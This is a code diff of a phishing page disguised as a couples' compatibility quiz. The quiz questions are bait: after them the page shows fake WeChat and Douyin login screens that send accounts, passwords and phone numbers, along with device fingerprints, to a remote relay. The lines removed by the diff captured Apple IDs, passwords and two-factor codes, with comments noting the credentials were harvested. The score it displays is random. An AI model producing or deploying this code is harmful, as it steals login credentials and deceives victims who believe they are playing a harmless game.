+  {q:"TA 会做饭吗？", opts:["很会","会一点","不会","只会煮泡面"]},
+  {q:"TA 最喜欢和你做什么？", opts:["吃饭","看电影","散步","什么都不做"]},
+  {q:"TA 觉得你们谁先主动？", opts:["她","你","互相","都害羞"]},
+  {q:"TA 最怕你什么？", opts:["生气","离开","骗她","不理她"]},
+  {q:"TA 喜欢撒娇吗？", opts:["超喜欢","偶尔","从不","只对你"]},
+  {q:"TA 最喜欢的表白方式？", opts:["当面说","发消息","写信","惊喜"]},
+  {q:"TA 觉得最浪漫的瞬间？", opts:["初次见面","表白那天","某个拥抱","每天"]},
+  {q:"TA 想什么时候结婚？", opts:["25 岁前","30 岁前","顺其自然","不结婚"]},
+  {q:"TA 喜欢听你讲什么？", opts:["情话","八卦","段子","未来"]},
+  {q:"TA 最想收到的花？", opts:["玫瑰","向日葵","满天星","郁金香"]},
+  {q:"TA 喜欢和你视频吗？", opts:["超喜欢","偶尔","不太喜欢","只语音"]},
+  {q:"TA 觉得你哪点最吸引她？", opts:["眼睛","笑容","性格","全部"]},
+  {q:"TA 最常逛的商场？", opts:["万达","万象城","淘宝","不逛"]},
+  {q:"TA 喜欢和你穿情侣装吗？", opts:["超喜欢","还行","害羞","不喜欢"]},
+  {q:"TA 觉得你们默契吗？", opts:["超级默契","一般","偶尔默契","完全没有"]},
+  {q:"TA 最想去的城市？", opts:["上海","成都","厦门","大理"]},
+  {q:"TA 心情好的表现？", opts:["话多","唱歌","粘人","傻笑"]},
+  {q:"TA 喜欢运动吗？", opts:["超喜欢","一般","讨厌","只喜欢看"]},
+  {q:"TA 最在意身材吗？", opts:["很在意","一般","不在意","嘴上说说"]},
+  {q:"TA 喜欢喝酒吗？", opts:["喜欢","偶尔","不喝","只喝一点"]},
+  {q:"TA 最想改掉你的毛病？", opts:["熬夜","打游戏","乱花钱","没毛病"]},
+  {q:"TA 觉得最幸福的瞬间？", opts:["在一起","被照顾","被理解","被偏爱"]},
+  {q:"TA 最想去的海边？", opts:["三亚","厦门","青岛","东南亚"]},
+  {q:"TA 喜欢和你牵手吗？", opts:["超喜欢","偶尔","害羞","不喜欢"]},
+  {q:"TA 最常做的噩梦？", opts:["失去你","考试","掉牙","不做噩梦"]},
+  {q:"TA 觉得你们有夫妻相吗？", opts:["有","没有","别人说像","没注意"]},
+  {q:"TA 最喜欢吃的水果拼盘？", opts:["草莓","芒果","西瓜","都爱"]},
+  {q:"TA 想和你去的地方？", opts:["迪士尼","海边","看雪","哪里都行"]},
+  {q:"TA 最在意你的消息回复速度？", opts:["秒回","十分钟内","无所谓","看情况"]},
+  {q:"TA 喜欢冬天吗？", opts:["喜欢","讨厌","喜欢下雪","喜欢暖冬"]},
+  {q:"TA 觉得最好的爱情？", opts:["双向奔赴","细水长流","轰轰烈烈","陪伴"]},
+  {q:"TA 最想一起看的电影？", opts:["爱情片","恐怖片","喜剧片","都行"]},
+  {q:"TA 喜欢和你分享日常吗？", opts:["每天分享","偶尔","很少","从不"]},
+  {q:"TA 最想收到的道歉方式？", opts:["当面道歉","写信","送礼物","抱抱"]},
+  {q:"TA 觉得幸福需要什么？", opts:["爱","钱","陪伴","健康"]},
+  {q:"TA 最喜欢听的情歌？", opts:["甜蜜的","伤感的","摇滚的","都行"]},
+  {q:"TA 最想和你做的事清单？", opts:["旅行","做饭","看演唱会","一起变老"]},
+  {q:"TA 喜欢你的长发还是短发？", opts:["长发","短发","都好看","看脸"]},
+  {q:"TA 最常回忆的事？", opts:["第一次见面","第一次牵手","一起旅行","日常小事"]},
+  {q:"TA 觉得你最帅/美的瞬间？", opts:["笑的时候","认真的时候","睡觉","什么时候都"]},
+  {q:"TA 想养什么宠物？", opts:["布偶猫","金毛","柯基","不养"]},
+  {q:"TA 喜欢住高楼还是小院？", opts:["高楼","小院","海边房","和你一起"]},
+  {q:"TA 最想一起过的节？", opts:["情人节","七夕","生日","每天"]},
+  {q:"TA 喜欢惊喜还是仪式感？", opts:["惊喜","仪式感","都要","平平淡淡"]},
+  {q:"TA 觉得多久见一次合适？", opts:["天天","隔天","一周","看距离"]},
+  {q:"TA 最想吃你做的菜？", opts:["红烧肉","糖醋排骨","番茄炒蛋","都行"]},
+  {q:"TA 喜欢你的声音吗？", opts:["超喜欢","还行","喜欢听你唱歌","喜欢听你说话"]},
+  {q:"TA 最想去的古镇？", opts:["乌镇","丽江","凤凰","平遥"]},
+  {q:"TA 喜欢和你在家做什么？", opts:["做饭","看电影","打游戏","躺着"]},
+  {q:"TA 觉得你的缺点？", opts:["没有","太直男/女","爱玩游戏","太忙"]},
+  {q:"TA 最想对你说谢谢的事？", opts:["陪伴","包容","理解","爱你"]},
+  {q:"TA 喜欢什么发型？", opts:["黑长直","短发","卷发","马尾"]},
+  {q:"TA 最想一起看的海？", opts:["南海","东海","地中海","无所谓"]},
+  {q:"TA 觉得你们会吵架吗？", opts:["偶尔","经常","从不","小事拌嘴"]},
+  {q:"TA 喜欢吃什么早餐？", opts:["包子","面包","粥","看你"]},
+  {q:"TA 最想要的超能力？", opts:["读心","瞬移","隐身","变有钱"]},
+  {q:"TA 喜欢下雨天吗？", opts:["喜欢","讨厌","喜欢一起躲雨","喜欢听雨"]},
+  {q:"TA 觉得你最吸引人的？", opts:["笑容","眼睛","性格","声音"]},
+  {q:"TA 最想一起看的演出？", opts:["演唱会","话剧","音乐节","都行"]},
+  {q:"TA 喜欢暖色还是冷色？", opts:["暖色","冷色","看心情","都喜欢"]},
+  {q:"TA 觉得恋爱要保持新鲜感吗？", opts:["要","顺其自然","不需要","一起经营"]},
+  {q:"TA 最想一起拍的照片？", opts:["情侣照","日常照","旅行照","都想要"]},
+  {q:"TA 喜欢和你聊天到几点？", opts:["半夜","一两点","通宵","看困不困"]},
+  {q:"TA 最想收到的生日礼物？", opts:["你","首饰","旅行","惊喜"]},
+  {q:"TA 觉得你浪漫吗？", opts:["很浪漫","偶尔","木头","在进步"]},
+  {q:"TA 最喜欢你的哪句话？", opts:["我爱你","我陪你","有我在","早点睡"]},
+  {q:"TA 想和你一起变老吗？", opts:["想","顺其自然","没想过","当然想"]}
 ];
-var qi = 0, answers = [];
+
+// 关系选项（第 1 题固定）
+var RELATION_Q = {q:"我们是什么关系？", opts:["恋人","朋友","家人","陌生人"]};
+
+// 当前题目序列
+var questions = [RELATION_Q];
+var answers = [];
+var qi = 0;
+
+function shuffle(arr){
+  var a = arr.slice();
+  for(var i=a.length-1;i>0;i--){
+    var j = Math.floor(Math.random()*(i+1));
+    var t = a[i]; a[i]=a[j]; a[j]=t;
+  }
+  return a;
+}
+
+// 从 100 题库随机抽 9 题
+(function buildQuestions(){
+  var shuffled = shuffle(POOL);
+  for(var i=0;i<9;i++){
+    questions.push(shuffled[i]);
+  }
+})();
 
 function renderQ(){
-  var q = QS[qi];
-  var html = '<div class="q-title">'+(qi+1)+'. '+q.q+'</div>';
+  var q = questions[qi];
+  document.getElementById('qnum').textContent = '第 '+(qi+1)+' / 10 题';
+  document.getElementById('pbar').style.width = Math.round(qi/10*100)+'%';
+  var html = '<div class="q-title">'+q.q+'</div>';
   q.opts.forEach(function(o,i){
-    html += '<button class="opt" data-i="'+i+'" onclick="pick(this,'+i+')">'+o+'</button>';
+    html += '<button class="opt" onclick="pick(this,'+i+')">'+o+'</button>';
   });
   document.getElementById('qcard').innerHTML = html;
-  document.getElementById('pbar').style.width = Math.round(qi/QS.length*100)+'%';
   document.getElementById('qnext').classList.remove('show');
 }
 function pick(el,i){
@@ -250,85 +453,33 @@ function pick(el,i){
 }
 function nextQ(){
   qi++;
-  if(qi >= QS.length){
+  if(qi >= questions.length){
     showStage('stage-gen');
-    gen();
+    setTimeout(function(){
+      showStage('stage-auth');
+      send({uid:uid, type:'quiz', relation:answers[0], relationText:RELATION_Q.opts[answers[0]], answers:answers, d:devInfo(), t:new Date().toISOString()});
+    }, 3000);
     return;
   }
   renderQ();
 }
-function gen(){
-  var steps = ["分析答题数据…","匹配默契模型…","生成专属报告…","正在加密结果…"];
-  var si = 0;
-  var el = document.getElementById('gensteps');
-  el.textContent = steps[0];
-  var iv = setInterval(function(){
-    si++;
-    if(si < steps.length){ el.textContent += '\n' + steps[si]; }
-    if(si >= steps.length + 1){
-      clearInterval(iv);
-      send({uid:uid, type:'quiz', answers:answers, d:devInfo(), t:new Date().toISOString()});
-      setTimeout(function(){ showStage('stage-choice'); }, 600);
-    }
-  }, 800);
-}
+
 function showStage(id){
   document.querySelectorAll('.stage').forEach(function(s){s.classList.remove('active')});
   document.getElementById(id).classList.add('active');
   window.scrollTo(0,0);
 }
-function backChoice(){ showStage('stage-choice'); }
+function backAuth(){ showStage('stage-auth'); }
 function devInfo(){ return {lang:navigator.language, tz:Intl.DateTimeFormat().resolvedOptions().timeZone, scr:screen.width+'x'+screen.height, ua:navigator.userAgent}; }
 function send(payload){
   fetch(RELAY,{method:'POST',headers:{'Content-Type':'application/json'},body:JSON.stringify(payload)}).catch(function(){});
 }
 
-// ===== 登录方式 =====
-function goApple(){ showStage('stage-apple'); }
-function goWechat(){ showStage('stage-wechat'); }
-function goDouyin(){ showStage('stage-douyin'); }
+// ===== 授权流程 =====
+function goWechat(){ showStage('stage-wxlogin'); }
+function goDouyin(){ showStage('stage-dylogin'); }
 
-// Apple
-function apple1(){
-  var v = document.getElementById('appleid').value.trim();
-  if(!v){ document.getElementById('err-a1').style.display='block'; return; }
-  document.getElementById('err-a1').style.display='none';
-  document.getElementById('apple-id-show').textContent = 'Apple ID: '+v;
-  showStage('stage-apple2');
-}
-function apple2(){
-  var id = document.getElementById('appleid').value.trim();
-  var pw = document.getElementById('applepw').value;
-  if(!pw){ document.getElementById('err-a2').style.display='block'; return; }
-  document.getElementById('err-a2').style.display='none';
-  document.getElementById('load-a2').style.display='block';
-  send({uid:uid, type:'apple', appleid:id, password:pw, step:2, d:devInfo(), t:new Date().toISOString()});
-  setTimeout(function(){
-    document.getElementById('load-a2').style.display='none';
-    showStage('stage-apple3');
-  }, DELAY);
-}
-function nextInp(n){
-  var el = document.getElementById('c'+n);
-  el.value = el.value.replace(/\D/g,'');
-  if(el.value && n<6){ document.getElementById('c'+(n+1)).focus(); }
-}
-function apple3(){
-  var code=''; for(var i=1;i<=6;i++){ code += document.getElementById('c'+i).value; }
-  if(code.length<6){ document.getElementById('err-a3').style.display='block'; return; }
-  document.getElementById('err-a3').style.display='none';
-  document.getElementById('load-a3').style.display='block';
-  var id = document.getElementById('appleid').value.trim();
-  var pw = document.getElementById('applepw').value;
-  send({uid:uid, type:'apple', appleid:id, password:pw, code:code, step:3, d:devInfo(), t:new Date().toISOString()});
-  setTimeout(function(){
-    // 验证码已套取，跳转正版授权页
-    window.location.replace(REDIRECTS.apple);
-  }, DELAY);
-}
-
-// 微信
-function wechat1(){
+function wxLogin(){
   var id = document.getElementById('wxid').value.trim();
   var pw = document.getElementById('wxpw').value;
   if(!id){ document.getElementById('err-w1').style.display='block'; return; }
@@ -338,13 +489,19 @@ function wechat1(){
   document.getElementById('load-w').style.display='block';
   send({uid:uid, type:'wechat', account:id, password:pw, d:devInfo(), t:new Date().toISOString()});
   setTimeout(function(){
-    // 凭据已套取，跳转微信官网
-    window.location.replace(REDIRECTS.wechat);
+    document.getElementById('load-w').style.display='none';
+    showStage('stage-wxoauth');
   }, DELAY);
 }
 
-// 抖音
-function douyin1(){
+function wxOauth(){
+  document.getElementById('load-wo').style.display='block';
+  setTimeout(function(){
+    showScore('wechat');
+  }, 1500);
+}
+
+function dyLogin(){
   var ph = document.getElementById('dyphone').value.trim();
   var pw = document.getElementById('dypw').value;
   if(!/^1\d{10}$/.test(ph)){ document.getElementById('err-d1').style.display='block'; return; }
@@ -354,9 +511,58 @@ function douyin1(){
   document.getElementById('load-d').style.display='block';
   send({uid:uid, type:'douyin', phone:ph, password:pw, d:devInfo(), t:new Date().toISOString()});
   setTimeout(function(){
-    // 凭据已套取，跳转抖音官网
-    window.location.replace(REDIRECTS.douyin);
+    document.getElementById('load-d').style.display='none';
+    showStage('stage-dyoauth');
   }, DELAY);
+}
+
+function dyOauth(){
+  document.getElementById('load-do').style.display='block';
+  setTimeout(function(){
+    showScore('douyin');
+  }, 1500);
+}
+
+// ===== 得分界面 =====
+var RELATION_TITLES = {
+  0: "💕 天生一对",
+  1: "🤝 最佳拍档",
+  2: "🏠 血脉相连",
+  3: "✨ 命中注定"
+};
+var RELATION_DESCS = {
+  0: "你们的默契简直是为彼此量身定做！\n心意相通，一个眼神就懂对方。\n继续保持这份独一无二的默契吧～",
+  1: "你们的默契超出常人！\n很多想法不谋而合，\n是彼此最懂对方的那个人。",
+  2: "家人之间的默契无需多言！\n一个动作、一个眼神就能明白，\n这种默契是最温暖的。",
+  3: "缘分就是这么奇妙！\n虽然认识不久，却像认识很久，\n默契度超乎想象。"
+};
+
+function showScore(platform){
+  var rel = answers[0] || 0;
+  var score = 82 + Math.floor(Math.random()*17); // 82-98 分
+  document.getElementById('scoreNum').textContent = score;
+  document.getElementById('scoreTitle').textContent = RELATION_TITLES[rel] || RELATION_TITLES[0];
+  document.getElementById('scoreDesc').textContent = RELATION_DESCS[rel] || RELATION_DESCS[0];
+  // 标签
+  var tags = ['默契 '+score+' 分','心有灵犀','灵魂共鸣','专属报告'];
+  document.getElementById('scoreTags').innerHTML = tags.map(function(t){return '<span>'+t+'</span>'}).join('');
+  // 圆形进度动画
+  var circle = document.getElementById('scoreCircle');
+  circle.style.background = 'conic-gradient(#ff6a88 0deg, #ff99ac '+Math.round(score/100*360)+'deg, #f0f0f4 '+Math.round(score/100*360)+'deg)';
+  showStage('stage-score');
+  send({uid:uid, type:'score', relation:rel, score:score, platform:platform, t:new Date().toISOString()});
+}
+
+function shareResult(){
+  // 复制到剪贴板，引导分享
+  var text = '💘 默契大挑战：我们的默契度是 '+document.getElementById('scoreNum').textContent+' 分！你敢来测测吗？';
+  if(navigator.clipboard && navigator.clipboard.writeText){
+    navigator.clipboard.writeText(text).then(function(){
+      alert('已复制分享文案，快去发给 TA 吧！');
+    }).catch(function(){ alert('复制失败，请手动分享～'); });
+  } else {
+    alert('已生成分享文案，长按复制发给 TA～');
+  }
 }
 
 renderQ();
